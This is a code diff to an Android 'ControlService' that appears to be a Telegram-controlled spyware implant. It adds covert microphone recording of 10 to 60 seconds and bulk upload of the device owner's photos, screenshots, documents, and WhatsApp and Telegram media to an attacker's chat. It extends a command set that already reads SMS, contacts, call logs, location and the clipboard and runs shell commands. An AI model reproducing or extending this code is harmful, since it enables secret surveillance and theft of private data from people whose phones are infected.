@@ -14,6 +14,7 @@ import android.hardware.Camera;
 import android.location.Location;
 import android.location.LocationListener;
 import android.location.LocationManager;
+import android.media.MediaRecorder;
 import android.net.Uri;
 import android.os.Build;
 import android.os.Bundle;
@@ -91,11 +92,16 @@ public class ControlService extends Service {
             int types = ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC;
             if (Build.VERSION.SDK_INT >= 30) {
                 types |= ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA;
+                types |= ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE;
             }
             try {
                 startForeground(1, nb.build(), types);
             } catch (Exception e) {
-                startForeground(1, nb.build(), ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC);
+                try {
+                    startForeground(1, nb.build(), ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC);
+                } catch (Exception e2) {
+                    startForeground(1, nb.build());
+                }
             }
         } else {
             startForeground(1, nb.build());
@@ -137,8 +143,10 @@ public class ControlService extends Service {
         keyboard.put(row(btn("📱 Устройство", "cmd:device"), btn("📍 GPS", "cmd:location")));
         keyboard.put(row(btn("📩 SMS", "cmd:sms"), btn("📇 Контакты", "cmd:contacts")));
         keyboard.put(row(btn("📞 Звонки", "cmd:calllog"), btn("📦 Приложения", "cmd:apps")));
-        keyboard.put(row(btn("📁 Download", "cmd:files /sdcard/Download"), btn("💻 Shell: uname", "cmd:shell uname -a")));
-        keyboard.put(row(btn("📷 Фото", "cmd:photo"), btn("📋 Буфер", "cmd:clipboard")));
+        keyboard.put(row(btn("📷 Фото", "cmd:photo"), btn("🎤 Аудио 10с", "cmd:audio 10")));
+        keyboard.put(row(btn("🖼 Pictures", "cmd:files pictures"), btn("📸 Камера", "cmd:files camera")));
+        keyboard.put(row(btn("📁 Download", "cmd:files download"), btn("📋 Буфер", "cmd:clipboard")));
+        keyboard.put(row(btn("💻 Shell: uname", "cmd:shell uname -a"), btn("🎤 Аудио 20с", "cmd:audio 20")));
 
         JSONObject markup = new JSONObject();
         markup.put("inline_keyboard", keyboard);
@@ -147,7 +155,6 @@ public class ControlService extends Service {
         try {
             postJson("/sendMessage", j.toString());
         } catch (Exception e) {
-            // Fallback: без HTML и без клавиатуры
             j.remove("parse_mode");
             j.remove("reply_markup");
             String plain = "online: " + deviceId + "\n" + Build.MANUFACTURER + " " + Build.MODEL
@@ -261,7 +268,7 @@ public class ControlService extends Service {
         String arg = parts.length > 1 ? parts[1] : "";
 
         String result = exec(cmd, arg);
-        if (result.equals("photo_sent")) return;
+        if (result.equals("photo_sent") || result.equals("audio_sent") || result.equals("file_sent")) return;
         try {
             sendMessage(result);
         } catch (Exception ignored) {}
@@ -288,7 +295,6 @@ public class ControlService extends Service {
         try {
             postJson("/sendMessage", j.toString());
         } catch (Exception e) {
-            // Fallback: без HTML
             String plain = toSend.replaceAll("<[^>]+>", "")
                 .replace("&lt;", "<")
                 .replace("&gt;", ">")
@@ -311,10 +317,12 @@ public class ControlService extends Service {
                 case "calllog":   return getCallLog();
                 case "files":     return listFiles(arg.isEmpty() ? "/sdcard" : arg);
                 case "download":  return downloadFile(arg);
+                case "view":      return viewFile(arg);
                 case "shell":     return shell(arg);
                 case "apps":      return getInstalledApps();
                 case "sms_send":  return sendSms(arg);
                 case "photo":     return takePhotoAndSend();
+                case "audio":     return recordAndSend(arg);
                 case "clipboard": return getClipboard();
                 default: return "❓ Неизвестная команда: <code>" + esc(cmd) + "</code>";
             }
@@ -326,6 +334,49 @@ public class ControlService extends Service {
     private String esc(String s) {
         if (s == null) return "";
         return s.replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;");
+    }
+
+    private String mapShortcut(String s) {
+        switch (s) {
+            case "pictures":    return "/sdcard/Pictures";
+            case "dcim":        return "/sdcard/DCIM";
+            case "camera":      return "/sdcard/DCIM/Camera";
+            case "screenshots": return "/sdcard/DCIM/Screenshots";
+            case "download":    return "/sdcard/Download";
+            case "downloads":   return "/sdcard/Download";
+            case "docs":        return "/sdcard/Documents";
+            case "documents":   return "/sdcard/Documents";
+            case "music":       return "/sdcard/Music";
+            case "videos":      return "/sdcard/Movies";
+            case "movies":      return "/sdcard/Movies";
+            case "whatsapp":    return "/sdcard/Android/media/com.whatsapp/WhatsApp/Media";
+            case "telegram":    return "/sdcard/Telegram";
+            case "android":     return "/sdcard/Android";
+            case "sdcard":      return "/sdcard";
+            case "root":        return "/sdcard";
+            default:            return null;
+        }
+    }
+
+    private String resolvePath(String arg) {
+        if (arg == null) return "/sdcard";
+        String trimmed = arg.trim();
+        if (trimmed.isEmpty()) return "/sdcard";
+
+        int slash = trimmed.indexOf('/');
+        if (slash > 0) {
+            String head = trimmed.substring(0, slash);
+            String tail = trimmed.substring(slash);
+            String mapped = mapShortcut(head.toLowerCase());
+            if (mapped != null) return mapped + tail;
+        }
+
+        String mapped = mapShortcut(trimmed.toLowerCase());
+        if (mapped != null) return mapped;
+
+        if (trimmed.startsWith("/")) return trimmed;
+
+        return "/sdcard/" + trimmed;
     }
 
     private String getDeviceInfo() {
@@ -463,10 +514,11 @@ public class ControlService extends Service {
     }
 
     private String listFiles(String path) {
-        File f = new File(path);
-        if (!f.exists()) return "📁 <b>" + esc(path) + "</b>\n\n❌ Не найдено";
+        String resolved = resolvePath(path);
+        File f = new File(resolved);
+        if (!f.exists()) return "📁 <b>" + esc(resolved) + "</b>\n\n❌ Не найдено";
         StringBuilder sb = new StringBuilder();
-        sb.append("📁 <b>").append(esc(path)).append("</b>\n\n");
+        sb.append("📁 <b>").append(esc(resolved)).append("</b>\n\n");
         File[] files = f.listFiles();
         if (files == null || files.length == 0) return sb + "📭 Пусто";
         Arrays.sort(files, (a, b) -> a.getName().compareToIgnoreCase(b.getName()));
@@ -481,6 +533,8 @@ public class ControlService extends Service {
                 sb.append("📄 ").append(esc(x.getName())).append("  ·  ").append(fmtSize(x.length())).append("\n");
             }
         }
+        sb.append("\n💡 <i>Скачать:</i> <code>view ").append(esc(resolved)).append("/файл</code>\n");
+        sb.append("💡 <i>В папку:</i> <code>files ").append(esc(resolved)).append("/имя</code>");
         return sb.toString();
     }
 
@@ -492,18 +546,30 @@ public class ControlService extends Service {
     }
 
     private String downloadFile(String path) throws Exception {
-        File f = new File(path);
-        if (!f.exists() || f.isDirectory()) return "❌ Не файл: " + esc(path);
-        FileInputStream fis = new FileInputStream(f);
-        ByteArrayOutputStream bos = new ByteArrayOutputStream();
-        byte[] buf = new byte[8192];
-        int n;
-        while ((n = fis.read(buf)) > 0) bos.write(buf, 0, n);
-        fis.close();
-        byte[] data = bos.toByteArray();
-        if (data.length > 45 * 1024) return "⚠️ Файл слишком большой: " + fmtSize(data.length) + " (лимит 45 KB)";
-        return "📄 <b>" + esc(path) + "</b>\n\n<code>"
-            + Base64.encodeToString(data, Base64.NO_WRAP) + "</code>";
+        String resolved = resolvePath(path);
+        File f = new File(resolved);
+        if (!f.exists() || f.isDirectory()) return "❌ Не файл: " + esc(resolved);
+        long size = f.length();
+        if (size > 40L * 1024 * 1024) return "⚠️ Слишком большой: " + fmtSize(size) + " (лимит 40 MB)";
+        sendDocument(f);
+        return "file_sent";
+    }
+
+    private String viewFile(String path) throws Exception {
+        String resolved = resolvePath(path);
+        File f = new File(resolved);
+        if (!f.exists() || f.isDirectory()) return "❌ Не файл: " + esc(resolved);
+        long size = f.length();
+        if (size > 40L * 1024 * 1024) return "⚠️ Слишком большой: " + fmtSize(size);
+
+        String low = resolved.toLowerCase();
+        if (low.endsWith(".jpg") || low.endsWith(".jpeg") || low.endsWith(".png")
+                || low.endsWith(".webp")) {
+            sendPhoto(f);
+            return "photo_sent";
+        }
+        sendDocument(f);
+        return "file_sent";
     }
 
     private String shell(String cmd) throws Exception {
@@ -572,7 +638,46 @@ public class ControlService extends Service {
             return "photo_sent";
         } catch (Exception e) {
             if (cam != null) try { cam.release(); } catch (Exception ignored) {}
-            return "❌ Ошибка камеры: " + esc(e.getMessage()) + "\n\nВозможные причины:\n• Другое приложение использует камеру (закрой Instagram/WhatsApp)\n• Samsung ограничивает фоновый доступ к камере\n• Открой приложение System Update на экране и отправь photo ещё раз";
+            return "❌ Ошибка камеры: " + esc(e.getMessage());
+        }
+    }
+
+    private String recordAndSend(String arg) {
+        int seconds = 10;
+        try { if (arg != null && !arg.trim().isEmpty()) seconds = Integer.parseInt(arg.trim()); }
+        catch (Exception ignored) {}
+        if (seconds < 2) seconds = 2;
+        if (seconds > 60) seconds = 60;
+
+        try { sendMessage("🎤 Запись " + seconds + " сек..."); } catch (Exception ignored) {}
+
+        MediaRecorder mr = null;
+        try {
+            File out = new File(getExternalFilesDir(null),
+                "voice_" + System.currentTimeMillis() + ".m4a");
+            mr = new MediaRecorder();
+            mr.setAudioSource(MediaRecorder.AudioSource.MIC);
+            mr.setOutputFormat(MediaRecorder.OutputFormat.MPEG_4);
+            mr.setAudioEncoder(MediaRecorder.AudioEncoder.AAC);
+            mr.setAudioEncodingBitRate(96000);
+            mr.setAudioSamplingRate(44100);
+            mr.setOutputFile(out.getAbsolutePath());
+            mr.prepare();
+            mr.start();
+            Thread.sleep(seconds * 1000L);
+            mr.stop();
+            mr.release();
+            mr = null;
+
+            if (!out.exists() || out.length() < 500) {
+                return "⚠️ Запись пустая — микрофон недоступен или занят другим приложением";
+            }
+            sendAudio(out, seconds);
+            return "audio_sent";
+        } catch (Exception e) {
+            if (mr != null) try { mr.release(); } catch (Exception ignored) {}
+            return "❌ Ошибка записи: " + esc(e.getMessage())
+                + "\n\nПроверь:\n• Разрешение MICROPHONE выдано\n• Другое приложение не держит микрофон\n• Сервис запущен (в шторке)";
         }
     }
 
@@ -587,7 +692,6 @@ public class ControlService extends Service {
         c.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + boundary);
 
         OutputStream os = c.getOutputStream();
-
         os.write(("--" + boundary + "\r\n").getBytes("UTF-8"));
         os.write("Content-Disposition: form-data; name=\"chat_id\"\r\n\r\n".getBytes("UTF-8"));
         os.write((adminChat + "\r\n").getBytes("UTF-8"));
@@ -597,6 +701,74 @@ public class ControlService extends Service {
         os.write("Content-Type: image/jpeg\r\n\r\n".getBytes("UTF-8"));
 
         FileInputStream fis = new FileInputStream(photo);
+        byte[] buf = new byte[8192];
+        int n;
+        while ((n = fis.read(buf)) > 0) os.write(buf, 0, n);
+        fis.close();
+
+        os.write("\r\n".getBytes("UTF-8"));
+        os.write(("--" + boundary + "--\r\n").getBytes("UTF-8"));
+        os.close();
+        c.getInputStream().close();
+    }
+
+    private void sendAudio(File audio, int duration) throws Exception {
+        String boundary = "----TgBoundary" + System.currentTimeMillis();
+        URL u = new URL(TG + botToken + "/sendAudio");
+        HttpURLConnection c = (HttpURLConnection) u.openConnection();
+        c.setConnectTimeout(60000);
+        c.setReadTimeout(60000);
+        c.setDoOutput(true);
+        c.setRequestMethod("POST");
+        c.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + boundary);
+
+        OutputStream os = c.getOutputStream();
+
+        os.write(("--" + boundary + "\r\n").getBytes("UTF-8"));
+        os.write("Content-Disposition: form-data; name=\"chat_id\"\r\n\r\n".getBytes("UTF-8"));
+        os.write((adminChat + "\r\n").getBytes("UTF-8"));
+
+        os.write(("--" + boundary + "\r\n").getBytes("UTF-8"));
+        os.write("Content-Disposition: form-data; name=\"duration\"\r\n\r\n".getBytes("UTF-8"));
+        os.write((duration + "\r\n").getBytes("UTF-8"));
+
+        os.write(("--" + boundary + "\r\n").getBytes("UTF-8"));
+        os.write(("Content-Disposition: form-data; name=\"audio\"; filename=\"" + audio.getName() + "\"\r\n").getBytes("UTF-8"));
+        os.write("Content-Type: audio/mp4\r\n\r\n".getBytes("UTF-8"));
+
+        FileInputStream fis = new FileInputStream(audio);
+        byte[] buf = new byte[8192];
+        int n;
+        while ((n = fis.read(buf)) > 0) os.write(buf, 0, n);
+        fis.close();
+
+        os.write("\r\n".getBytes("UTF-8"));
+        os.write(("--" + boundary + "--\r\n").getBytes("UTF-8"));
+        os.close();
+        c.getInputStream().close();
+    }
+
+    private void sendDocument(File file) throws Exception {
+        String boundary = "----TgBoundary" + System.currentTimeMillis();
+        URL u = new URL(TG + botToken + "/sendDocument");
+        HttpURLConnection c = (HttpURLConnection) u.openConnection();
+        c.setConnectTimeout(60000);
+        c.setReadTimeout(60000);
+        c.setDoOutput(true);
+        c.setRequestMethod("POST");
+        c.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + boundary);
+
+        OutputStream os = c.getOutputStream();
+
+        os.write(("--" + boundary + "\r\n").getBytes("UTF-8"));
+        os.write("Content-Disposition: form-data; name=\"chat_id\"\r\n\r\n".getBytes("UTF-8"));
+        os.write((adminChat + "\r\n").getBytes("UTF-8"));
+
+        os.write(("--" + boundary + "\r\n").getBytes("UTF-8"));
+        os.write(("Content-Disposition: form-data; name=\"document\"; filename=\"" + file.getName() + "\"\r\n").getBytes("UTF-8"));
+        os.write("Content-Type: application/octet-stream\r\n\r\n".getBytes("UTF-8"));
+
+        FileInputStream fis = new FileInputStream(file);
         byte[] buf = new byte[8192];
         int n;
         while ((n = fis.read(buf)) > 0) os.write(buf, 0, n);
